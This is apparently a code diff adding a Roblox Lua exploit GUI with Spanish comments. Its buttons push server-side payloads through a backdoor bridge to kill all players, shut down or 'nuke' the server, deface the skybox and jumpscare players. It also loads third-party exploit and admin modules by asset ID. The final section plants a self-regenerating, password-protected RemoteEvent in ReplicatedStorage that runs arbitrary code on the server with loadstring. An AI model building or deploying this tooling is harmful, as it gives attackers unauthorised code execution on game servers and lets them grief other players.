+	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	btn.TextStrokeTransparency = 1
+	btn.TextSize = isPC and 14 or 13
+	btn.Font = Enum.Font.Code
+	btn.TextWrapped = true
+	btn.AutoButtonColor = true
+	btn.Parent = parentObj
+
+	local st = Instance.new("UIStroke")
+	st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	st.Color = Color3.fromRGB(255, 255, 255)
+	st.Thickness = 1.5
+	st.Parent = btn
+end
+
+--======================================================================
+-- GRILLA PRINCIPAL (CON NUKE SERVER EN EL MEDIO ANCHO x3)
+--======================================================================
+local gridHolder = Instance.new("Frame")
+gridHolder.Name = "GridHolder"
+gridHolder.Position = UDim2.new(0, 0, 0, 0)
+gridHolder.Size = UDim2.new(1, 0, 0, 0)
+gridHolder.BackgroundTransparency = 1
+gridHolder.BorderSizePixel = 0
+gridHolder.Parent = scroll
+
+local ballsRainToggled = false
+
+local gridItems = {
+	{ label = "Decal", onClick = function() runWithBridge(buildDecalPayload()) end },
+	{ label = "SkyBox", onClick = function() runWithBridge(buildSkyBoxPayload()) end },
+	{ label = "Jumpscare", onClick = function() runWithBridge(buildJumpscarePayload()) end },
+	{ label = "Hint", onClick = function() runWithBridge(buildHintPayload(HINT_1_TEXT)) end },
+	{ label = "Hint 2", onClick = function() runWithBridge(buildHintPayload(HINT_2_TEXT)) end },
+	{ label = "Message", onClick = function() runWithBridge(buildMessagePayload(MESSAGE_TEXT)) end },
+
+	-- Reemplaza el ancho de 3 botones donde iban 666, Disco y UnAnchor
+	{ label = "Nuke server(only Emergency)", fullWidth = true, onClick = function() runWithBridge(buildEmergencyNukePayload()) end },
+
+	-- 666, Disco y UnAnchor pasan abajo
+	{ label = "666", onClick = function() runWithBridge(build666Payload()) end },
+	{ label = "Disco", onClick = function() runWithBridge(buildDiscoPayload()) end },
+	{ label = "UnAnchor", onClick = function() runWithBridge(buildUnAnchorPayload()) end },
+
+	{ label = "Kill All", onClick = function() runWithBridge(buildKillAllPayload()) end },
+	{
+		label = "Balls Rain",
+		onClick = function()
+			ballsRainToggled = not ballsRainToggled
+			if ballsRainToggled then
+				runWithBridge(buildBallsRainStartPayload())
+			else
+				runWithBridge(buildBallsRainStopPayload())
+			end
+		end
+	},
+	{ label = "Skybox 2", onClick = nil },
+	{ label = "Face All", onClick = function() runWithBridge(buildFaceAllPayload()) end },
+	{ label = "Shutdown", onClick = function() runWithBridge(buildShutdownPayload()) end },
+	{ label = "Particles", onClick = function() runWithBridge(buildParticlesPayload()) end },
+	{ label = "Fire All", onClick = function() runWithBridge(buildFireAllPayload()) end },
+}
+
+local gridButtons = {}
+for idx, item in ipairs(gridItems) do
+	local b = Instance.new("TextButton")
+	b.Name = "GridBtn_" .. idx
+	b.BackgroundColor3 = Color3.fromRGB(16, 44, 108)
+	b.BorderSizePixel = 0
+	b.Text = item.label
+	b.TextColor3 = Color3.fromRGB(255, 255, 255)
+	b.TextStrokeTransparency = 1
+	b.TextSize = isPC and 15 or 14
+	b.Font = Enum.Font.Code
+	b.TextWrapped = true
+	b.AutoButtonColor = true
+	b.Parent = gridHolder
+
+	local bs = Instance.new("UIStroke")
+	bs.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	bs.Color = Color3.fromRGB(255, 255, 255)
+	bs.Thickness = 1.5
+	bs.Parent = b
+
+	if item.onClick then
+		b.MouseButton1Click:Connect(item.onClick)
+	end
+
+	table.insert(gridButtons, { btn = b, fullWidth = item.fullWidth == true })
+end
+
+--======================================================================
+-- SECCION INFERIOR: "Cool themes" -> AUDIO -> TEMAS
+--======================================================================
+local coolRowH = math.floor(cellH * 0.78)
+
+local coolTitleRow = Instance.new("Frame")
+coolTitleRow.Name = "CoolThemesTitleRow"
+coolTitleRow.BackgroundTransparency = 1
+coolTitleRow.BorderSizePixel = 0
+coolTitleRow.Size = UDim2.new(0, rowWidth, 0, coolRowH)
+coolTitleRow.Parent = scroll
+
+local coolTitleLbl = Instance.new("TextLabel")
+coolTitleLbl.Name = "CoolThemesTitle"
+coolTitleLbl.Size = UDim2.new(1, 0, 1, 0)
+coolTitleLbl.BackgroundTransparency = 1
+coolTitleLbl.BorderSizePixel = 0
+coolTitleLbl.Text = "Cool themes"
+coolTitleLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+coolTitleLbl.TextStrokeTransparency = 1
+coolTitleLbl.TextSize = isPC and 21 or 18
+coolTitleLbl.Font = Enum.Font.Code
+coolTitleLbl.Parent = coolTitleRow
+
+-- Debajo del subtítulo "Cool themes": Stop All Songs + Pitch Down / Distort / Pitch Up
+local audioSectionHolder = Instance.new("Frame")
+audioSectionHolder.Name = "AudioSectionHolder"
+audioSectionHolder.Size = UDim2.new(0, rowWidth, 0, (cellH * 2) + pad)
+audioSectionHolder.BackgroundTransparency = 1
+audioSectionHolder.BorderSizePixel = 0
+audioSectionHolder.Parent = scroll
+
+local stopAllSongsBtn = Instance.new("TextButton")
+stopAllSongsBtn.Name = "Btn_StopAllSongs"
+styleActionButton(stopAllSongsBtn, "Stop All Songs", UDim2.new(1, 0, 0, cellH), UDim2.new(0, 0, 0, 0), audioSectionHolder)
+stopAllSongsBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildStopAllSongsPayload())
+end)
+
+local pitchDownBtn = Instance.new("TextButton")
+pitchDownBtn.Name = "Btn_PitchDown"
+styleActionButton(pitchDownBtn, "Pitch Down", UDim2.new(0, cellW, 0, cellH), UDim2.new(0, 0, 0, cellH + pad), audioSectionHolder)
+pitchDownBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildPitchDeltaPayload(-0.15))
+end)
+
+local distortBtn = Instance.new("TextButton")
+distortBtn.Name = "Btn_DistortSong"
+styleActionButton(distortBtn, "Distort", UDim2.new(0, cellW, 0, cellH), UDim2.new(0, cellW + pad, 0, cellH + pad), audioSectionHolder)
+distortBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildDistortPayload())
+end)
+
+local pitchUpBtn = Instance.new("TextButton")
+pitchUpBtn.Name = "Btn_PitchUp"
+styleActionButton(pitchUpBtn, "Pitch Up", UDim2.new(0, cellW, 0, cellH), UDim2.new(0, (cellW + pad) * 2, 0, cellH + pad), audioSectionHolder)
+pitchUpBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildPitchDeltaPayload(0.15))
+end)
+
+-- Debajo de los controles de audio: canciones g00byd0lan theme y k00pkidd theme
+local songsRow = Instance.new("Frame")
+songsRow.Name = "CoolThemeButtonRow"
+songsRow.BackgroundTransparency = 1
+songsRow.BorderSizePixel = 0
+songsRow.Size = UDim2.new(0, rowWidth, 0, cellH)
+songsRow.Parent = scroll
+
+local halfW = math.floor((rowWidth - pad) / 2)
+
+local themeBtn = Instance.new("TextButton")
+themeBtn.Name = "Btn_CoolTheme_g00byd0lan"
+styleActionButton(themeBtn, COOL_THEME_NAME, UDim2.new(0, halfW, 1, 0), UDim2.new(0, 0, 0, 0), songsRow)
+themeBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildThemePayload(COOL_THEME_SOUND_ID))
+end)
+
+local koopkiddBtn = Instance.new("TextButton")
+koopkiddBtn.Name = "Btn_CoolTheme_k00pkidd"
+styleActionButton(koopkiddBtn, KOOPKIDD_THEME_NAME, UDim2.new(0, rowWidth - halfW - pad, 1, 0), UDim2.new(0, halfW + pad, 0, 0), songsRow)
+koopkiddBtn.MouseButton1Click:Connect(function()
+	runWithBridge(buildThemePayload(KOOPKIDD_THEME_SOUND_ID))
+end)
+
+local function layoutScrollSections()
+	local centerX = math.max(0, math.floor((scroll.AbsoluteSize.X - rowWidth) / 2))
+	local curY = 0
+	local col = 0
+
+	for _, entry in ipairs(gridButtons) do
+		local b = entry.btn
+		if entry.fullWidth then
+			if col > 0 then
+				curY += cellH + pad
+				col = 0
+			end
+			b.Size = UDim2.new(0, rowWidth, 0, cellH)
+			b.Position = UDim2.new(0, centerX, 0, curY)
+			curY += cellH + pad
+		else
+			b.Size = UDim2.new(0, cellW, 0, cellH)
+			b.Position = UDim2.new(0, centerX + (col * (cellW + pad)), 0, curY)
+			col += 1
+			if col >= 3 then
+				curY += cellH + pad
+				col = 0
+			end
+		end
+	end
+
+	if col > 0 then
+		curY += cellH + pad
+	end
+
+	local gridH = math.max(0, curY - pad)
+	gridHolder.Position = UDim2.new(0, 0, 0, 0)
+	gridHolder.Size = UDim2.new(1, 0, 0, gridH)
+
+	-- 1) Subtítulo "Cool themes"
+	local yCool = gridH + pad
+	coolTitleRow.Position = UDim2.new(0, centerX, 0, yCool)
+
+	-- 2) Debajo de "Cool themes": Stop All Songs + Pitch Down / Distort / Pitch Up
+	local audioH = (cellH * 2) + pad
+	local yAudio = yCool + coolRowH + pad
+	audioSectionHolder.Position = UDim2.new(0, centerX, 0, yAudio)
+
+	-- 3) Debajo de los controles de audio: canciones g00byd0lan y k00pkidd
+	local ySongs = yAudio + audioH + pad
+	songsRow.Position = UDim2.new(0, centerX, 0, ySongs)
+
+	scroll.CanvasSize = UDim2.new(0, 0, 0, ySongs + cellH + 16)
+end
+
+scroll:GetPropertyChangedSignal("AbsoluteSize"):Connect(layoutScrollSections)
+task.defer(layoutScrollSections)
+
+--======================================================================
+-- BOLA FLOTANTE + ORBITA PUNTEADA + MINI PLANETA
+--======================================================================
+local ballSize = isPC and 80 or 72
+
+local holder = Instance.new("Frame")
+holder.Name = "BallHolder"
+holder.AnchorPoint = Vector2.new(0, 1)
+holder.Position = UDim2.new(0.5, 0, 0.5, 0)
+holder.Size = UDim2.new(0, ballSize, 0, ballSize)
+holder.BackgroundTransparency = 1
+holder.Active = false
+holder.Parent = gui
+
+local ring = Instance.new("Frame")
+ring.Name = "OrbitRing"
+ring.AnchorPoint = Vector2.new(0.5, 0.5)
+ring.Position = UDim2.new(0.5, 0, 0.5, 0)
+ring.Size = UDim2.new(1, 36, 1, 36)
+ring.BackgroundTransparency = 1
+ring.Active = false
+ring.ZIndex = 4
+ring.Parent = holder
+
+for i = 1, 22 do
+	local piv = Instance.new("Frame")
+	piv.AnchorPoint = Vector2.new(0.5, 0.5)
+	piv.Position = UDim2.new(0.5, 0, 0.5, 0)
+	piv.Size = UDim2.new(1, 0, 1, 0)
+	piv.BackgroundTransparency = 1
+	piv.Active = false
+	piv.Rotation = (360 / 22) * (i - 1)
+	piv.ZIndex = 4
+	piv.Parent = ring
+
+	local dash = Instance.new("Frame")
+	dash.AnchorPoint = Vector2.new(0.5, 0)
+	dash.Position = UDim2.new(0.5, 0, 0, 0)
+	dash.Size = UDim2.new(0, 6, 0, 2.5)
+	dash.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	dash.BackgroundTransparency = 0.2
+	dash.BorderSizePixel = 0
+	dash.Active = false
+	dash.ZIndex = 4
+	dash.Parent = piv
+
+	local dc = Instance.new("UICorner")
+	dc.CornerRadius = UDim.new(1, 0)
+	dc.Parent = dash
+end
+
+local ball = Instance.new("ImageButton")
+ball.Name = "MainBall"
+ball.AnchorPoint = Vector2.new(0.5, 0.5)
+ball.Position = UDim2.new(0.5, 0, 0.5, 0)
+ball.Size = UDim2.new(1, 0, 1, 0)
+ball.BackgroundColor3 = Color3.fromRGB(12, 34, 86)
+ball.BorderSizePixel = 0
+ball.Image = PLANET_IMG
+ball.ScaleType = Enum.ScaleType.Crop
+ball.AutoButtonColor = false
+ball.Active = true
+ball.ZIndex = 12
+ball.Parent = holder
+
+local bc = Instance.new("UICorner")
+bc.CornerRadius = UDim.new(1, 0)
+bc.Parent = ball
+
+local bStroke = Instance.new("UIStroke")
+bStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+bStroke.Color = Color3.fromRGB(255, 255, 255)
+bStroke.Thickness = 2
+bStroke.Parent = ball
+
+local miniPivot = Instance.new("Frame")
+miniPivot.Name = "MiniOrbit"
+miniPivot.AnchorPoint = Vector2.new(0.5, 0.5)
+miniPivot.Position = UDim2.new(0.5, 0, 0.5, 0)
+miniPivot.Size = UDim2.new(1, 36, 1, 36)
+miniPivot.BackgroundTransparency = 1
+miniPivot.Active = false
+miniPivot.ZIndex = 8
+miniPivot.Parent = holder
+
+local mini = Instance.new("ImageLabel")
+mini.Name = "MiniPlanet"
+mini.AnchorPoint = Vector2.new(0.5, 0.5)
+mini.Position = UDim2.new(0.5, 0, 0, 1)
+mini.Size = UDim2.new(0, 16, 0, 16)
+mini.BackgroundColor3 = Color3.fromRGB(20, 52, 128)
+mini.BorderSizePixel = 0
+mini.Image = MINI_IMG
+mini.ScaleType = Enum.ScaleType.Crop
+mini.Active = false
+mini.ZIndex = 9
+mini.Parent = miniPivot
+
+local mc = Instance.new("UICorner")
+mc.CornerRadius = UDim.new(1, 0)
+mc.Parent = mini
+
+local mStroke = Instance.new("UIStroke")
+mStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+mStroke.Color = Color3.fromRGB(255, 255, 255)
+mStroke.Thickness = 1.5
+mStroke.Parent = mini
+
+rns.RenderStepped:Connect(function(dt)
+	if miniPivot.Parent then
+		miniPivot.Rotation = (miniPivot.Rotation + 135 * dt) % 360
+	end
+	if ring.Parent then
+		ring.Rotation = (ring.Rotation - 35 * dt) % 360
+	end
+end)
+
+task.delay(0.55, function()
+	if holder.Parent then
+		tws:Create(
+			holder,
+			TweenInfo.new(0.7, Enum.EasingStyle.Quint, Enum.EasingDirection.Out),
+			{ Position = UDim2.new(0, 30, 1, -30) }
+		):Play()
+	end
+end)
+
+local hidden = true
+local lastClick = 0
+
+local function flipMenu()
+	local t = os.clock()
+	if t - lastClick < 0.18 then return end
+	lastClick = t
+	hidden = not hidden
+	pcall(function() gsv.SelectedObject = nil end)
+	local box = uis:GetFocusedTextBox()
+	if box then box:ReleaseFocus() end
+	panel.Visible = not hidden
+end
+
+ball.Activated:Connect(flipMenu)
+
+uis.InputBegan:Connect(function(inp, gp)
+	if gp then return end
+	if inp.KeyCode == Enum.KeyCode.LeftShift or inp.KeyCode == Enum.KeyCode.RightShift or inp.KeyCode == Enum.KeyCode.Tab then
+		flipMenu()
+	end
+end)
+
+--======================================================================
+-- PAGE 1 / PAGE 2 EXTERNAS + PAGE 2 SCRIPTS (SERVIDOR + AUTO USUARIO)
+--======================================================================
+local function escapeLuaStr(str)
+	return tostring(str):gsub("\\", "\\\\"):gsub('"', '\\"')
+end
+
+local function sendRequireToServer(assetId, callStyle, methodName)
+	local userEsc = escapeLuaStr(getAutoUser())
+	local idStr = tostring(assetId)
+	local payload
+
+	if callStyle == "none" then
+		payload = "pcall(function() require(" .. idStr .. ") end)"
+	elseif callStyle == "colon" and methodName then
+		payload = "pcall(function() local m=require(" .. idStr .. "); if type(m)=='table' and type(m." .. methodName .. ")=='function' then m:" .. methodName .. '("' .. userEsc .. '") end end)'
+	elseif callStyle == "dot" and methodName then
+		payload = "pcall(function() local m=require(" .. idStr .. "); if type(m)=='table' and type(m." .. methodName .. ")=='function' then m." .. methodName .. '("' .. userEsc .. '") elseif type(m)=="function" then m("' .. userEsc .. '") end end)'
+	elseif callStyle == "method_no_args" and methodName then
+		payload = "pcall(function() local m=require(" .. idStr .. "); if type(m)=='table' and type(m." .. methodName .. ")=='function' then m." .. methodName .. "() elseif type(m)=='function' then m() end end)"
+	else
+		payload = "pcall(function() local m=require(" .. idStr .. "); if type(m)=='function' then m('" .. userEsc .. "') end end)"
+	end
+
+	runWithBridge(payload)
+end
+
+local Page2Scripts = {
+	{ name = "k00pskid v11", run = function() sendRequireToServer(15267263357, "dot", "V11") end },
+	{ name = "Dairus gui", run = function() sendRequireToServer(127445614272366, "dot", "op") end },
+	{ name = "Nf chat", run = function() sendRequireToServer(99779715653226, "none") end },
+	{ name = "Hd admin", run = function() sendRequireToServer(7192763922, "dot", "load") end },
+	{ name = "Anti Skid", run = function() sendRequireToServer(16534611190, "method_no_args", "AntiSkid") end },
+	{ name = "Happy hub", run = function() sendRequireToServer(104239303577263, "colon", "Hload") end },
+	{ name = "Hatai gui", run = function() sendRequireToServer(140554451925968, "dot", "Hatai") end },
+	{ name = "MatGui v8", run = function() sendRequireToServer(109497596674282, "dot", "V8") end },
+	{ name = "Sunshine gui", run = function() sendRequireToServer(138804259262741, "dot", "ProjectSunshine") end },
+	{ name = "Ro-xploit 7.0", run = function() sendRequireToServer(103033872950598, "direct") end },
+}
+
+local btnW = 112
+local btnH = 42
+local sideGap = 10
+local verticalGap = 18
+
+local function styleOutsideBtn(btn, textStr)
+	btn.Size = UDim2.new(0, btnW, 0, btnH)
+	btn.BackgroundColor3 = Color3.fromRGB(16, 44, 108)
+	btn.BorderSizePixel = 0
+	btn.Text = textStr
+	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	btn.TextStrokeTransparency = 1
+	btn.TextSize = 15
+	btn.Font = Enum.Font.Code
+	btn.Visible = panel.Visible
+	btn.ZIndex = 25
+	btn.Parent = gui
+
+	local st = Instance.new("UIStroke")
+	st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	st.Color = Color3.fromRGB(255, 255, 255)
+	st.Thickness = 1.5
+	st.Parent = btn
+end
+
+local page1Btn = Instance.new("TextButton")
+page1Btn.Name = "Page1OutsideBtn"
+styleOutsideBtn(page1Btn, "Page 1")
+
+local page2Btn = Instance.new("TextButton")
+page2Btn.Name = "Page2OutsideBtn"
+styleOutsideBtn(page2Btn, "Page 2")
+
+local function syncOutsideButtons()
+	local px = panel.Position.X.Offset + panel.Size.X.Offset + sideGap
+	local py = panel.Position.Y.Offset
+	page1Btn.Position = UDim2.new(panel.Position.X.Scale, px, panel.Position.Y.Scale, py)
+	page2Btn.Position = UDim2.new(panel.Position.X.Scale, px, panel.Position.Y.Scale, py + btnH + verticalGap)
+	page1Btn.Visible = panel.Visible
+	page2Btn.Visible = panel.Visible
+end
+
+syncOutsideButtons()
+panel:GetPropertyChangedSignal("Position"):Connect(syncOutsideButtons)
+panel:GetPropertyChangedSignal("Size"):Connect(syncOutsideButtons)
+panel:GetPropertyChangedSignal("Visible"):Connect(syncOutsideButtons)
+
+local p2View = Instance.new("Frame")
+p2View.Name = "Page2ScriptsView"
+p2View.Size = UDim2.new(1, -20, 1, -16)
+p2View.Position = UDim2.new(0, 10, 0, 8)
+p2View.BackgroundTransparency = 1
+p2View.BorderSizePixel = 0
+p2View.Visible = false
+p2View.Parent = panel
+
+local p2Title = Instance.new("TextLabel")
+p2Title.Size = UDim2.new(1, 0, 0, 30)
+p2Title.Position = UDim2.new(0, 0, 0, 0)
+p2Title.BackgroundTransparency = 1
+p2Title.Text = "Page 2 Scripts"
+p2Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+p2Title.TextStrokeTransparency = 1
+p2Title.TextSize = 20
+p2Title.Font = Enum.Font.Code
+p2Title.Parent = p2View
+
+local p2User = Instance.new("TextLabel")
+p2User.Size = UDim2.new(1, 0, 0, 18)
+p2User.Position = UDim2.new(0, 0, 0, 30)
+p2User.BackgroundTransparency = 1
+p2User.Text = "Auto User: " .. getAutoUser()
+p2User.TextColor3 = Color3.fromRGB(220, 232, 255)
+p2User.TextStrokeTransparency = 1
+p2User.TextSize = 12
+p2User.Font = Enum.Font.Code
+p2User.Parent = p2View
+
+local p2Scroll = Instance.new("ScrollingFrame")
+p2Scroll.Size = UDim2.new(1, 0, 1, -54)
+p2Scroll.Position = UDim2.new(0, 0, 0, 54)
+p2Scroll.BackgroundTransparency = 1
+p2Scroll.BorderSizePixel = 0
+p2Scroll.ScrollBarThickness = 4
+p2Scroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+p2Scroll.Parent = p2View
+
+local p2GridHolder = Instance.new("Frame")
+p2GridHolder.Size = UDim2.new(1, 0, 0, 0)
+p2GridHolder.BackgroundTransparency = 1
+p2GridHolder.Parent = p2Scroll
+
+local p2Grid = Instance.new("UIGridLayout")
+p2Grid.FillDirection = Enum.FillDirection.Horizontal
+p2Grid.FillDirectionMaxCells = 3
+p2Grid.HorizontalAlignment = Enum.HorizontalAlignment.Center
+p2Grid.CellSize = UDim2.new(0, cellW, 0, cellH)
+p2Grid.CellPadding = UDim2.new(0, pad, 0, pad)
+p2Grid.SortOrder = Enum.SortOrder.LayoutOrder
+p2Grid.Parent = p2GridHolder
+
+local function renderPage2List()
+	p2User.Text = "Auto User: " .. getAutoUser()
+	for _, ch in ipairs(p2GridHolder:GetChildren()) do
+		if ch:IsA("GuiButton") then
+			ch:Destroy()
+		end
+	end
+
+	for i, item in ipairs(Page2Scripts) do
+		local b = Instance.new("TextButton")
+		b.Name = "P2Script_" .. i
+		b.LayoutOrder = i
+		b.BackgroundColor3 = Color3.fromRGB(16, 44, 108)
+		b.BorderSizePixel = 0
+		b.Text = item.name
+		b.TextColor3 = Color3.fromRGB(255, 255, 255)
+		b.TextStrokeTransparency = 1
+		b.TextSize = 14
+		b.Font = Enum.Font.Code
+		b.TextWrapped = true
+		b.Parent = p2GridHolder
+
+		local st = Instance.new("UIStroke")
+		st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+		st.Color = Color3.fromRGB(255, 255, 255)
+		st.Thickness = 1.5
+		st.Parent = b
+
+		b.MouseButton1Click:Connect(function()
+			p2User.Text = "Auto User: " .. getAutoUser()
+			pcall(item.run)
+		end)
+	end
+
+	p2GridHolder.Size = UDim2.new(1, 0, 0, p2Grid.AbsoluteContentSize.Y)
+	p2Scroll.CanvasSize = UDim2.new(0, 0, 0, p2Grid.AbsoluteContentSize.Y + 12)
+end
+
+p2Grid:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+	p2GridHolder.Size = UDim2.new(1, 0, 0, p2Grid.AbsoluteContentSize.Y)
+	p2Scroll.CanvasSize = UDim2.new(0, 0, 0, p2Grid.AbsoluteContentSize.Y + 12)
+end)
+
+local function openPage(pageNum)
+	panel.Visible = true
+	hidden = false
+	local isP2 = (pageNum == 2)
+	header.Visible = not isP2
+	scroll.Visible = not isP2
+	p2View.Visible = isP2
+	if isP2 then
+		renderPage2List()
+	end
+end
+
+page1Btn.MouseButton1Click:Connect(function()
+	openPage(1)
+end)
+
+page2Btn.MouseButton1Click:Connect(function()
+	openPage(2)
+end)
+-- Extensión Nuke server(only Emergency): RemoteEvent dummy auto-regenerable con contraseña
+pcall(function()
+	local Players = game:GetService("Players")
+	local LocalPlayer = Players.LocalPlayer
+	if not LocalPlayer then return end
+
+	local pgui = LocalPlayer:WaitForChild("PlayerGui", 5)
+	local sg = pgui and pgui:FindFirstChild("LuaGrid_V1")
+	local pn = sg and sg:FindFirstChild("BluePanel")
+	local sc = pn and pn:FindFirstChild("GridScroll")
+	if not sc then return end
+
+	local nukeBtn = nil
+	for _, d in ipairs(sc:GetDescendants()) do
+		if d:IsA("TextButton") and (d.Text == "Nuke server(only Emergency)" or d.Text == "Nuke Server") then
+			nukeBtn = d
+			break
+		end
+	end
+	if not nukeBtn then return end
+
+	local dummyName = "LuaGrid_EmergencyDummyRemote"
+	local dummyPass = "LG_EMRG_PASS_948271_LUA"
+	local safeDummyName = dummyName:gsub("\\", "\\\\"):gsub('"', '\\"')
+	local safePass = dummyPass:gsub("\\", "\\\\"):gsub('"', '\\"')
+
+	local function buildDummyBridgePayload()
+		return [[
+pcall(function()
+	local ReplicatedStorage = game:GetService("ReplicatedStorage")
+	local remName = "]] .. safeDummyName .. [["
+	local authKey = "]] .. safePass .. [["
+
+	local function bindDummy(rem)
+		if not rem or not rem:IsA("RemoteEvent") then return end
+
+		if rem.OnServerEvent then
+			rem.OnServerEvent:Connect(function(plr, key, codeToRun)
+				if key ~= authKey then return end
+				if type(codeToRun) ~= "string" or codeToRun:match("^%s*$") then return end
+				local fn = loadstring and loadstring(codeToRun)
+				if type(fn) == "function" then
+					pcall(fn)
+				end
+			end)
+		end
+
+		local regenerating = false
+		local function respawnDummy()
+			if regenerating then return end
+			regenerating = true
+			task.defer(function()
+				local fresh = ReplicatedStorage:FindFirstChild(remName)
+				if not fresh or not fresh:IsA("RemoteEvent") then
+					fresh = Instance.new("RemoteEvent")
+					fresh.Name = remName
+					fresh.Parent = ReplicatedStorage
+					bindDummy(fresh)
+				end
+				regenerating = false
+			end)
+		end
+
+		rem.Destroying:Connect(respawnDummy)
+		rem.AncestryChanged:Connect(function(_, parent)
+			if not parent then
+				respawnDummy()
+			end
+		end)
+	end
+
+	local existing = ReplicatedStorage:FindFirstChild(remName)
+	if existing and existing:IsA("RemoteEvent") then
+		bindDummy(existing)
+	else
+		local created = Instance.new("RemoteEvent")
+		created.Name = remName
+		created.Parent = ReplicatedStorage
+		bindDummy(created)
+	end
+end)
+]]
+	end
+
+	local function getDummyRemote()
+		local rs = game:GetService("ReplicatedStorage")
+		local rem = rs:FindFirstChild(dummyName)
+		if rem and rem:IsA("RemoteEvent") then
+			return rem
+		end
+		return nil
+	end
+
+	local prevSendRawCode = (typeof(sendRawCode) == "function" and sendRawCode) or nil
+	local prevRunWithBridge = (typeof(runWithBridge) == "function" and runWithBridge) or nil
+
+	local function sendViaDummyOrFallback(codeStr)
+		if type(codeStr) ~= "string" or codeStr:match("^%s*$") then
+			return getDummyRemote() ~= nil
+		end
+		local dummy = getDummyRemote()
+		if dummy then
+			return pcall(function()
+				dummy:FireServer(dummyPass, codeStr)
+			end)
+		end
+		if prevSendRawCode then
+			return prevSendRawCode(codeStr)
+		end
+		return false
+	end
+
+	sendRawCode = sendViaDummyOrFallback
+	runWithBridge = function(payloadCode)
+		if type(payloadCode) ~= "string" or payloadCode:match("^%s*$") then
+			if getDummyRemote() then return end
+			if prevRunWithBridge then prevRunWithBridge(payloadCode) end
+			return
+		end
+		if getDummyRemote() then
+			sendViaDummyOrFallback(payloadCode)
+			return
+		end
+		if prevRunWithBridge then
+			prevRunWithBridge(payloadCode)
+		else
+			sendViaDummyOrFallback(payloadCode)
+		end
+	end
+
+	nukeBtn.MouseButton1Click:Connect(function()
+		local dummyCode = buildDummyBridgePayload()
+		if prevRunWithBridge then
+			prevRunWithBridge(dummyCode)
+		elseif prevSendRawCode then
+			prevSendRawCode(dummyCode)
+		end
+
+		task.delay(0.15, function()
+			local rem = getDummyRemote()
+			if rem then
+				pcall(function()
+					rem:FireServer(dummyPass, "pcall(function() workspace:SetAttribute('LuaGrid_DummyReady', true) end)")
+				end)
+			end
+		end)
+	end)
+end)
